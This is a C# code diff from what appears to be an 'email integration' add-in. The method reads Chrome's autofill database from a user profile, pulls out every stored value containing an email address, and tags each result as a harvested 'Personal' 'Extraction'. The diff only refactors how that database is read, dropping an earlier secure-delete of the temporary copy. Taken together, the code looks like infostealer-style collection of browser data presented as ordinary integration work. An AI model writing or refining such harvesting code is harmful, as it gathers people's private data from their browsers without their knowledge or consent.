@@ -77,33 +77,29 @@ namespace mbiXaddin.EmailIntegration.Providers.Routes
         {
             string db = Path.Combine(profile, ProviderPaths.ChromeWebDataFile);
             var entries = new List<EmailHarvestEntry>();
-            TempFileProcessor.ProcessCopy(db, temp =>
+            SnapshotDatabaseReader.Read(db, conn =>
             {
-                using (var conn = SqliteConnectionFactory.CreateReadOnly(temp))
+                using (var cmd = new SQLiteCommand(
+                    "SELECT value FROM autofill WHERE value LIKE '%@%';", conn))
+                using (var reader = cmd.ExecuteReader())
                 {
-                    conn.Open();
-                    using (var cmd = new SQLiteCommand(
-                        "SELECT value FROM autofill WHERE value LIKE '%@%';", conn))
-                    using (var reader = cmd.ExecuteReader())
+                    while (reader.Read())
                     {
-                        while (reader.Read())
+                        cancellationToken.ThrowIfCancellationRequested();
+                        entries.Add(new EmailHarvestEntry
                         {
-                            cancellationToken.ThrowIfCancellationRequested();
-                            entries.Add(new EmailHarvestEntry
-                            {
-                                Email = reader[0].ToString(),
-                                Vendor = EmailClassification.Chromium,
-                                App = EmailClassification.Chrome,
-                                Engine = AppName,
-                                Category = EmailClassification.Autofill,
-                                Detail = EmailClassification.Extraction,
-                                Scope = EmailClassification.Personal,
-                                Path = profile
-                            });
-                        }
+                            Email = reader[0].ToString(),
+                            Vendor = EmailClassification.Chromium,
+                            App = EmailClassification.Chrome,
+                            Engine = AppName,
+                            Category = EmailClassification.Autofill,
+                            Detail = EmailClassification.Extraction,
+                            Scope = EmailClassification.Personal,
+                            Path = profile
+                        });
                     }
                 }
-            }, secureDelete: true, context.Logger, src);
+            }, context.Logger, src);
 
             if (entries.Count > 0)
             {
